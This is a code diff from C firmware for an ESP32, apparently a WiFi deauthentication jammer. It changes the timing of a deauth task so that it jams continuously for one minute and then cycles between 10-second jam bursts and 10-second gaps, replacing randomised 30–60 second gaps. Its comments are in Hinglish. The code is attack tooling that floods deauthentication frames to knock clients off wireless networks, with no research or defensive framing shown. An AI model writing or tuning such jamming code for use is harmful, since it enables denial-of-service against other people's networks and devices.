@@ -3752,7 +3752,7 @@ static void deauth_normal_task(void *arg) {
     if (!s_deauth_targets[idx].active) { vTaskDelete(NULL); return; }
     uint8_t frame[26];
     int64_t now_ms = esp_timer_get_time() / 1000;
-    int64_t jam_until = now_ms + DEAUTH_JAM_MIN_MS;
+    int64_t jam_until = now_ms + DEAUTH_JAM_MIN_MS;   /* pehla 1 min continuous */
     bool in_jam = true;
     int64_t burst_until = 0;
     int64_t next_burst = 0;
@@ -3762,19 +3762,16 @@ static void deauth_normal_task(void *arg) {
         if (in_jam) {
             if (now_ms >= jam_until) {
                 in_jam = false;
-                int pick = (int)(esp_random() % 3);
-                int gap_s = (pick == 0) ? 30 : (pick == 1) ? 45 : 60;
-                next_burst = now_ms + (int64_t)gap_s * 1000;
+                burst_until = 0;
+                next_burst = now_ms + 10000;   /* 10s gap */
             }
         } else {
             if (burst_until == 0 && now_ms >= next_burst) {
-                burst_until = now_ms + DEAUTH_BURST_MS;
+                burst_until = now_ms + 10000;  /* 10s jam */
             }
             if (burst_until > 0 && now_ms >= burst_until) {
                 burst_until = 0;
-                int pick = (int)(esp_random() % 3);
-                int gap_s = (pick == 0) ? 30 : (pick == 1) ? 45 : 60;
-                next_burst = now_ms + (int64_t)gap_s * 1000;
+                next_burst = now_ms + 10000;   /* phir 10s gap */
             }
         }
         if (in_jam || burst_until > 0) {
